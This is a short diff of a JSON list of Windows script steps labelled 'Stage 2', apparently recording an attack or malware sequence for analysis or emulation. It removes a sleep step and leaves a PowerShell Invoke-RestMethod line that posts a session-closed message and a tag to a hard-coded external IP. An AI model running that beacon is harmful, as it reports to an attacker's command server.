@@ -42,12 +42,6 @@
   {
    "kind": "script",
    "platform": "windows",
-   "raw": "Start-Sleep -Seconds 3",
-   "section": "Stage 2"
-  },
-  {
-   "kind": "script",
-   "platform": "windows",
    "raw": "Invoke-RestMethod -Uri \"http://195.3.222.251/stuk-phase\" -Method Post -Body @{ message = \"GSESSION CLOSED\"; tag = $tag }",
    "section": "Stage 2"
   },
